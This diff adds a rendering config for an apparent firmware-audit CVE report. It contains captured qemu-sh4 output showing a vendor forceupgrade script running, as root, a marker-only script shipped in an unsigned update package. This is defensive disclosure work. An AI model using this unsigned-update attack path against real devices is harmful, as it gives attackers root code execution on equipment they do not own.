@@ -1,0 +1,33 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/PBI/3800D__B04-18/image/5_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  [
+   11,
+   11
+  ],
+  [
+   20,
+   20
+  ],
+  [
+   21,
+   21
+  ],
+  [
+   24,
+   24
+  ],
+  [
+   26,
+   26
+  ],
+  [
+   30,
+   30
+  ]
+ ],
+ "title": "Level 2, qemu-sh4 user mode: vendor forceupgrade runs the script shipped inside an unsigned update package (real captured output)",
+ "code": "[Level 2  qemu-sh4 user mode: the unmodified vendor script /bin/forceupgrade\n[          (sha256 2ccce83e...b358b = target.tgz!target/main/forceupgrade, line 1 \"#!/bin/sh\")\n[  run as uid 0 inside a bwrap jail; Debian SH4 BusyBox stands in for the device BusyBox; attacker package = target.tgz]\n== lab jail: uid=0 gid=0 groups=65534,0,65534 | sh4 under qemu-sh4 user mode | /bin/sh -> /emu/xh | /bin/tar -> /emu/xh ==\n== /bin/forceupgrade is the vendor script (first line): #!/bin/sh ==\n== /bin/forceupgrade before the test (vendor script from target.tgz) ==\n2ccce83e2473dd9c1142082fa2b7095aafdf823f2d13c213ddf5706a406f358b  /bin/forceupgrade\n-rwxr-xr-x    1 0        0            10473 Dec 28 20:23 /bin/forceupgrade\n== package dropped into /var/ftp/pub (as the web upload / FTP would do) ==\n-rw-r--r--    1 0        0            10240 Dec 28 20:23 /var/ftp/pub/target.tgz\n-rw-r--r-- root/root       339 2026-12-28 16:00:00 target/main/forceupgrade\n-rw-r--r-- root/root        60 2026-12-28 16:00:00 target/main/CB7102.bin\n-rw-r--r-- root/root        63 2026-12-28 16:00:00 target/main/version\n== run the vendor script exactly as 'forceupgrade &' does (output starts) ==\ntarget/\ntarget/main/\ntarget/main/forceupgrade\ntarget/main/CB7102.bin\ntarget/main/version\n[pkg-script] package-supplied script is running: uid=0 gid=0 groups=65534,0,65534 | argv0=/bin/forceupgrade\n[pkg-script] wrote /tmp/pwned_by_unsigned_package: B04-18-UNSIGNED-UPDATE-POC\n== vendor script exit code: 1 ==\n== /bin/forceupgrade after the test ==\n-rwxrwxrwx    1 0        0              339 Dec 28 16:00 /bin/forceupgrade\n#!/bin/sh\n# attacker-controlled \"updater\" shipped inside the unsigned update package (lab marker only)\necho \"[pkg-script] package-supplied script is running: $(id) | argv0=$0\"\n== files created by the package-supplied script ==\n-rw-r--r--    1 0        0               27 Dec 28 20:23 /tmp/pwned_by_unsigned_package\nB04-18-UNSIGNED-UPDATE-POC"
+}
